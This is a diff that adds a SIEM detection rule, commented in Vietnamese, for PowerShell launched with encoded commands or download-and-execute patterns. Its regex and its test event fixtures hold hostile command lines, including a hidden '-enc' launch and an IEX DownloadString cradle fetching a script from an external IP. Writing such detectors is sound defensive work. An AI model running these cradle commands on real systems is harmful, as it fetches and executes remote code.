@@ -1,0 +1,26 @@
+# Cần bật "Include command line in process creation events" cho sự kiện 4688, hay dùng Sysmon. Chưa thử trên máy
+# Windows thật (TD-79).
+id: windows-powershell-ma-hoa
+version: 1
+name: PowerShell chạy lệnh mã hoá hay tải mã về
+author: siem-go
+license: MIT
+severity: medium
+mode: record
+every: 1m
+window: 5m
+entity: [device.hostname, user.name]
+requires: [process.cmd_line]
+technique: [T1059.001, T1027]
+ignore_when: 'Bộ cài hay công cụ quản máy truyền script dài bằng -EncodedCommand.'
+suspicious_when: 'Tiến trình cha là Word, Excel, trình duyệt hay một dịch vụ web.'
+query: |
+  class_uid=1007 process.name IN (powershell.exe, pwsh.exe)
+  process.cmd_line =~ "\s[-/](e|ec|en|enc|enco|encod|encode|encoded|encodedcommand)\s+[A-Za-z0-9+/=]{20,}|FromBase64String|DownloadString\(|\bIEX\b"
+tests:
+  - match: {parser: windows-security, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Security</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="SubjectUserName">an</Data><Data Name="NewProcessId">0x1a2c</Data><Data Name="NewProcessName">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="CommandLine">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</Data><Data Name="ProcessId">0x3f0</Data><Data Name="ParentProcessName">C:\Windows\explorer.exe</Data></EventData></Event>'}
+  - match: {parser: sysmon, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Sysmon"/><EventID>1</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="ProcessId">4242</Data><Data Name="Image">C:\Program Files\PowerShell\7\pwsh.exe</Data><Data Name="CommandLine">pwsh -c IEX (New-Object Net.WebClient).DownloadString(http://45.9.1.2/a.ps1)</Data><Data Name="User">CORP\an</Data><Data Name="ParentProcessId">1000</Data><Data Name="ParentImage">C:\Windows\explorer.exe</Data></EventData></Event>'}
+  # Gần giống: tham số bắt đầu bằng -e nhưng không phải lệnh mã hoá.
+  - no_match: {parser: windows-security, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Security</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="SubjectUserName">an</Data><Data Name="NewProcessId">0x1a2c</Data><Data Name="NewProcessName">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="CommandLine">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -ExecutionPolicy Bypass -File C:\scripts\backup.ps1</Data><Data Name="ProcessId">0x3f0</Data><Data Name="ParentProcessName">C:\Windows\explorer.exe</Data></EventData></Event>'}
+  # Tiến trình khác có chữ -enc.
+  - no_match: {parser: windows-security, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Security</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="SubjectUserName">an</Data><Data Name="NewProcessId">0x1a2c</Data><Data Name="NewProcessName">C:\tools\ffmpeg.exe</Data><Data Name="CommandLine">ffmpeg.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</Data><Data Name="ProcessId">0x3f0</Data><Data Name="ParentProcessName">C:\Windows\explorer.exe</Data></EventData></Event>'}
